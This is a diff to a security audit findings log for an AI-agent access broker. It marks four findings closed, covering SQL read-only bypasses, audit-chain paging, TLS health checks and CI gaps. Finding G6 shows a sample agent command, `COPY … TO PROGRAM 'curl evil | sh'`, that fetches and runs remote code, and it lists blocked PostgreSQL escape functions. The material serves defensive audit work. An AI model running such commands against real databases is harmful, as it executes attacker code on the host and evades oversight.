@@ -3,7 +3,7 @@
 > 🟢 **Living document** — a finding is added when it is found and marked closed in the same
 > change that closes it (see the [docs hub](README.md)).
 >
-> Last updated: 2026-10-19 · Reflects: Phases 0–15 (v0.1.13). **Audit of 2026-10-19:** two
+> Last updated: 2026-10-19 · Reflects: Phases 0–16 (v0.1.14). **Audit of 2026-10-19:** two
 > independent read-only reviews (the agent-facing path; persistence, HA, operations and the
 > administration surface) plus tooling (`govulncheck`, `gosec` at every confidence,
 > per-function coverage). Every finding below was verified against the code before it was
@@ -114,7 +114,7 @@ on both surfaces; once the window is used up every request from that address, va
 is 429 until it resets. `PAM_TRUSTED_PROXY_HOPS` picks the client from `X-Forwarded-For` behind
 proxies you control; a spoofed leading entry does not move the key. Per replica (documented).
 
-### G6. `db_query` read-only mode does not stop server-side side effects; no SQL tripwires ship; least privilege is not required — open
+### G6. `db_query` read-only mode does not stop server-side side effects; no SQL tripwires ship; least privilege is not required — closed (Phase 16)
 
 `READ ONLY` prevents writes to tables. It does not block `COPY (…) TO PROGRAM` (command
 execution on the database host for a role with `pg_execute_server_program` or superuser),
@@ -125,11 +125,14 @@ the SQL guard; no document says the vaulted role must not be superuser.
 *Scenario:* an agent allowed `mode: read_only` on a target whose vaulted role is superuser runs
 `COPY (SELECT 1) TO PROGRAM 'curl evil | sh'` — executed, audited as a read.
 
-*Fix:* require and document a least-privilege role (no superuser, no
-`pg_read_server_files` / `pg_execute_server_program` / `pg_signal_backend`); ship SQL tripwires
-(`\bCOPY\b.*\bPROGRAM\b`, `\bpg_read_file\b`, `\bpg_ls_dir\b`, `\bdblink`,
-`\bpg_terminate_backend\b`, `\blo_(im|ex)port\b`); `SET LOCAL statement_timeout` and a fixed
-`search_path` before the statement.
+*Closed:* `dbexec` refuses, before any connection, the server-side escape hatches a READ ONLY
+transaction does not stop (`COPY … PROGRAM`, `pg_read_file`/`pg_ls_dir`/…, `dblink`,
+`pg_terminate_backend`/`pg_cancel_backend`, `pg_reload_conf`, `lo_import`/`lo_export`,
+`SET ROLE`/`SESSION AUTHORIZATION`, `ALTER SYSTEM`, `CREATE EXTENSION`) — a built-in tripwire,
+not configurable away; the statement runs under `SET LOCAL statement_timeout`/`lock_timeout` so
+the server enforces the bound too; the example deny list ships SQL patterns; the manual requires
+a least-privilege role and says which role attributes and memberships must be absent. The real
+control remains the role: PAMvMCP cannot make a superuser safe.
 
 ---
 
@@ -200,22 +203,24 @@ row ambiguous and satisfies `approvers: [admin]` in the shipped policies by *nam
 usernames, so the bootstrap principal and the role names in `approvers:` cannot be spelled by a
 user.
 
-### G13. `GET /api/audit/chain` is unclamped and `verify` loads the whole chain — open
+### G13. `GET /api/audit/chain` is unclamped and `verify` loads the whole chain — closed (Phase 16)
 
 `listChain` passes `limit` straight through (0 = all); `auditchain.Verify` calls
 `ListChain(ctx, 0)`. On a large chain an auditor pulls the table into one replica, and under
 the compose `statement_timeout=30s` verification starts failing as "chain unreadable".
 
-*Fix:* clamp `listChain`, add a cursor, and verify in id-ordered pages.
+*Closed:* `GET /api/audit/chain?after=<id>&limit=` is clamped and paged by id; `Verify` walks
+the chain in pages of 1000 through `ListChainAfter`.
 
-### G14. Health checks break the moment native TLS is enabled; `/readyz` never touches the store — open
+### G14. Health checks break the moment native TLS is enabled; `/readyz` never touches the store — closed (Phase 16)
 
 `-healthcheck` dials `https://127.0.0.1:…` with a default client (the certificate must carry a
 loopback SAN); the Kubernetes probes use `httpGet` without `scheme: HTTPS`; `/readyz` is the
 `/healthz` handler, so a replica with a dead pool stays Ready.
 
-*Fix:* a loopback health listener or `ServerName`/skip-verify on loopback only; document
-`scheme: HTTPS`; ping the store in `readyz`.
+*Closed:* `-healthcheck` skips certificate verification on its loopback probe of its own
+process (liveness is the question; no outside request is affected); `/readyz` pings the store
+and answers 503 when it is unreachable; the manifests note `scheme: HTTPS` for native TLS.
 
 ### G15. A failed `loadUpstreamTools` at startup is logged, not fatal — closed (Phase 14)
 
@@ -238,14 +243,16 @@ The chain row exists (invariant 5 holds) but reads `failed: context canceled`.
 tools' own timeouts; an agent or approver that disconnects no longer turns a completed action
 into `failed: context canceled`.
 
-### G18. CI does not prove the HA claim on PostgreSQL, never boots the image, and the manifests pin a stale image — open
+### G18. CI does not prove the HA claim on PostgreSQL, never boots the image, and the manifests pin a stale image — closed (Phase 16)
 
 `TestApprovalAcrossReplicas` runs on memstore only; the image job runs `-version`; no
 upgrade-path (older `schema_migrations`) test; `deploy/k8s/deployment.yaml` pins `v0.1.7`,
 which lacks migrations 0004–0005 and `db_query`.
 
-*Fix:* gate the HA test on `PAM_TEST_DATABASE_URL` like the contract suite; boot the image with
-the memory store and hit `/healthz`; bump the tag with each release.
+*Closed:* `TestApprovalAcrossReplicasPostgres` races two deciders on two brokers over a live
+PostgreSQL and requires exactly one winner; CI boots the image on the memory store and runs its
+own `-healthcheck` against it; the live-database packages run with `-p 1` because they share
+one database; the image tag is bumped with each release.
 
 ---
 
@@ -344,6 +351,7 @@ window; a `PAM_MASTER_KEY` rotation has no re-wrap tool for `credentials` and `k
 
 | Date | Change |
 | --- | --- |
+| 2026-10-19 | Phase 16 closes G6, G13, G14, G18 — the last High and the remaining Medium findings. |
 | 2026-10-19 | Phase 15 closes G5, G8, G9, G10, G16, G17. |
 | 2026-10-19 | Phase 14 closes G2, G3, G4, G11, G12, G15, G19 and the `ListPins` half of G25. |
 | 2026-10-19 | Phase 13 closes G1 and G7. |
